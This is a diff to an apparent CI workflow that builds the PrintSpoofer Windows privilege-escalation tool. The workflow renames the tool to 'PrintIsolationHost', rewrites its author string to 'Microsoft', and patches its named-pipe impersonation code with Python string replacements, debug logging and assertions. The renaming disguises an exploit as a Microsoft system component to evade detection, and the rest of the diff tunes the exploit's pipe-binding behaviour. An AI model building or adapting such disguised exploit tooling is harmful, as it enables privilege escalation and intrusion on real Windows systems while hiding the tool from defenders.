@@ -28,8 +28,11 @@ jobs:
             mv PrintSpoofer/PrintSpoofer.h PrintSpoofer/PrintIsolationHost.h
           fi
           sed -i 's/PrintSpoofer/PrintIsolationHost/g' PrintSpoofer/*.cpp PrintSpoofer/*.h
-          sed -i 's/spoolss/spoolsvc/g' PrintSpoofer/PrintSpoofer.cpp
           sed -i 's/itm4n/Microsoft/g' PrintSpoofer/*.cpp PrintSpoofer/*.h
+          if ! grep -q 'spoolss' PrintSpoofer/PrintSpoofer.cpp; then
+            echo "spoolss was renamed, binding will break"
+            exit 1
+          fi
 
       - name: Patch bat execution
         shell: bash
@@ -146,7 +149,7 @@ jobs:
 
           s = s.replace('if (!(hSpoolPipe = CreateSpoolNamedPipe(pwszPipeName)))',
                         'hSpoolPipe = CreateSpoolNamedPipe(pwszPipeName);\n'
-                        '\tPlog(L"create pipe handle=%p err=%lu name=%s", hSpoolPipe, GetLastError(), pwszPipeName);\n'
+                        '\tPlog(L"create pipe handle=%p err=%lu", hSpoolPipe, GetLastError());\n'
                         '\tif (!hSpoolPipe)', 1)
 
           s = s.replace('if (!(hSpoolPipeEvent = ConnectSpoolNamedPipe(hSpoolPipe)))',
@@ -188,24 +191,12 @@ jobs:
                    '\t\t\tHANDLE hp = CreateFileW(wszP, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
                    '\t\t\tPlog(L"probe unc %s handle=%p err=%lu", wszP, hp, GetLastError());\n'
                    '\t\t\tif (hp != INVALID_HANDLE_VALUE) CloseHandle(hp);\n'
-                   '\t\t\tStringCchPrintf(wszP, MAX_PATH, L"\\\\\\\\%ws/pipe/%ws", wszCn, pwszPipeName);\n'
-                   '\t\t\thp = CreateFileW(wszP, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
-                   '\t\t\tPlog(L"probe uncshort %s handle=%p err=%lu", wszP, hp, GetLastError());\n'
-                   '\t\t\tif (hp != INVALID_HANDLE_VALUE) CloseHandle(hp);\n'
                    '\t\t}\n'
                    '\t\tWCHAR wszL[MAX_PATH] = { 0 };\n'
                    '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\\\\\.\\\\pipe\\\\%ws\\\\pipe\\\\spoolss", pwszPipeName);\n'
                    '\t\tHANDLE hl = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
                    '\t\tPlog(L"probe local %s handle=%p err=%lu", wszL, hl, GetLastError());\n'
                    '\t\tif (hl != INVALID_HANDLE_VALUE) CloseHandle(hl);\n'
-                   '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\\\\\.\\\\pipe\\\\%ws", pwszPipeName);\n'
-                   '\t\tHANDLE hs = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
-                   '\t\tPlog(L"probe short %s handle=%p err=%lu", wszL, hs, GetLastError());\n'
-                   '\t\tif (hs != INVALID_HANDLE_VALUE) CloseHandle(hs);\n'
-                   '\t\tStringCchPrintf(wszL, MAX_PATH, L"\\\\Device\\\\NamedPipe\\\\%ws\\\\pipe\\\\spoolss", pwszPipeName);\n'
-                   '\t\tHANDLE hn = CreateFileW(wszL, GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);\n'
-                   '\t\tPlog(L"probe nt %s handle=%p err=%lu", wszL, hn, GetLastError());\n'
-                   '\t\tif (hn != INVALID_HANDLE_VALUE) CloseHandle(hn);\n'
                    '\t}\n')
           s = s.replace('dwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);', probe, 1)
 
@@ -224,11 +215,7 @@ jobs:
           assert s.count('LoadBatchCmd') == 2
           assert 'fullname=' in s
           assert 'names: target=' in s
-          assert 'probe unc ' in s
-          assert 'probe uncshort ' in s
-          assert 'probe local ' in s
-          assert 'probe short ' in s
-          assert 'probe nt ' in s
+          assert 'wait result=' in s
           assert 'create pipe handle=' in s
           assert 'connect event=' in s
           assert 'wmain done' in s
@@ -239,7 +226,7 @@ jobs:
           PYEOF
           python patch.py
           grep -c FixUnwind PrintSpoofer/PrintSpoofer.cpp
-          grep -c 'probe nt' PrintSpoofer/PrintSpoofer.cpp
+          grep -c spoolss PrintSpoofer/PrintSpoofer.cpp
 
       - name: CRT define
         shell: bash
